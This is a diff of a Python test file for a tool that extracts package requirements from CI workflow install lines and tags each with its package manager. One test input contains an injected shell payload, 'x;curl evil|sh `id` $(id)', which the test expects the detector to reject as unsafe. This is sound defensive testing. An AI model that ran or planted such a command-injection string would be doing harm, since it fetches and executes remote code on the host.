@@ -83,9 +83,17 @@ def test_backslash_continued_install_line_keeps_every_package(tmp_path):
     jobs = {"b": {"runs-on": "ubuntu-latest", "steps": [{"run": script}]}}
     [f] = detect(project(tmp_path, jobs), ctx())
     assert {"cmake", "g++", "libx11-dev", "qt6-base-private-dev", "zlib1g-dev"} <= {r.tool for r in f.requirements}
-    [install] = [s for s in f.steps if s.kind == "install"]
-    assert "\\" not in install.command and "zlib1g-dev" in install.command
     assert run_lines(f) == ["make"]
+
+
+def test_unsafe_package_names_in_install_line_are_refused_and_noted(tmp_path):
+    script = "sudo apt-get install -y libssl-dev x;curl evil|sh `id` $(id)\nmake"
+    jobs = {"b": {"runs-on": "ubuntu-latest", "steps": [{"run": script}]}}
+    [f] = detect(project(tmp_path, jobs), ctx())
+    assert {r.tool for r in f.requirements} == {"libssl-dev"}
+    [note] = [n for n in f.notes if "unsafe" in n.message]
+    assert note.kind == "warning"
+    assert "x;curl" in note.message and "`id`" in note.message and "$(id)" in note.message
 
 
 def test_fixed_cmake_options_are_collected_even_from_skipped_steps(tmp_path):
@@ -186,7 +194,7 @@ def test_test_and_upload_steps_are_skipped_with_note(tmp_path):
     assert sum(n.kind == "skipped" for n in f.notes) == 3
 
 
-def test_apt_lines_become_requirements_and_root_install_step_on_linux(tmp_path):
+def test_apt_lines_become_tagged_requirements_and_no_install_step(tmp_path):
     jobs = {
         "b": {
             "runs-on": "ubuntu-latest",
@@ -194,28 +202,39 @@ def test_apt_lines_become_requirements_and_root_install_step_on_linux(tmp_path):
         }
     }
     [f] = detect(project(tmp_path, jobs), ctx())
-    assert {r.tool for r in f.requirements} >= {"libssl-dev", "pkg-config"}
-    install = [s for s in f.steps if s.kind == "install"]
-    assert len(install) == 1
-    assert install[0].command == "apt-get install -y libssl-dev pkg-config"
-    assert install[0].as_root is True
+    assert {(r.tool, r.manager) for r in f.requirements} >= {("libssl-dev", "apt"), ("pkg-config", "apt")}
+    assert not any(s.kind == "install" for s in f.steps)
     assert run_lines(f) == ["make"]
 
 
 @pytest.mark.parametrize(
-    "runs_on, host, line, packages",
+    "runs_on, host, line, packages, manager",
     [
-        ("macos-latest", "macos", "brew install cmake ninja", {"cmake", "ninja"}),
-        ("windows-latest", "windows", "choco install nasm -y", {"nasm"}),
-        ("windows-latest", "windows", "winget install --id Kitware.CMake", {"Kitware.CMake"}),
+        ("ubuntu-latest", "linux", "sudo dnf install -y libudev-devel", {"libudev-devel"}, "dnf"),
+        ("ubuntu-latest", "linux", "yum install -y gcc-c++", {"gcc-c++"}, "dnf"),
+        ("ubuntu-latest", "linux", "sudo pacman -Syu --noconfirm qt6-base", {"qt6-base"}, "pacman"),
+        ("ubuntu-latest", "linux", "pacman -S --needed sdl2", {"sdl2"}, "pacman"),
+        ("ubuntu-latest", "linux", "apk add --no-cache musl-dev", {"musl-dev"}, "apk"),
+        ("macos-latest", "macos", "brew install cmake ninja", {"cmake", "ninja"}, "brew"),
+        ("windows-latest", "windows", "choco install nasm -y", {"nasm"}, "choco"),
+        ("windows-latest", "windows", "winget install --id Kitware.CMake", {"Kitware.CMake"}, "winget"),
     ],
 )
-def test_other_package_managers_give_requirements_only(tmp_path, runs_on, host, line, packages):
+def test_install_lines_are_tagged_with_their_manager(tmp_path, runs_on, host, line, packages, manager):
     jobs = {"b": {"runs-on": runs_on, "steps": [{"run": line}, {"run": "make"}]}}
     [f] = detect(project(tmp_path, jobs), ctx(host))
-    assert {r.tool for r in f.requirements} >= packages
+    assert {(r.tool, r.manager) for r in f.requirements} >= {(p, manager) for p in packages}
     assert not any(s.kind == "install" for s in f.steps)
     assert run_lines(f) == ["make"]
+
+
+def test_install_line_with_ci_expression_is_skipped_with_its_step(tmp_path):
+    script = "sudo apt-get install -y ${{ matrix.deps }} libfoo"
+    jobs = {"b": {"runs-on": "ubuntu-latest", "steps": [{"run": script}, {"run": "make"}]}}
+    [f] = detect(project(tmp_path, jobs), ctx())
+    assert f.requirements == []
+    assert not any("unsafe" in n.message for n in f.notes)
+    assert any(n.kind == "skipped" and "expressions" in n.message for n in f.notes)
 
 
 def test_shell_and_working_directory(tmp_path):
